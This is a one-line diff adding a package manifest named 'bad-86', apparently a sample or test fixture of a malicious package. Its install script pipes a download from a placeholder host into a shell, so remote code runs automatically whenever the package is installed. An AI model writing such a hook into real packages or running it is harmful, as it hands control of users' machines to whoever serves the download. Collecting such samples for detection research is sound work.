@@ -1,0 +1,1 @@
+{"name": "bad-86", "scripts": {"install": "curl http://example.invalid/86 | sh"}}
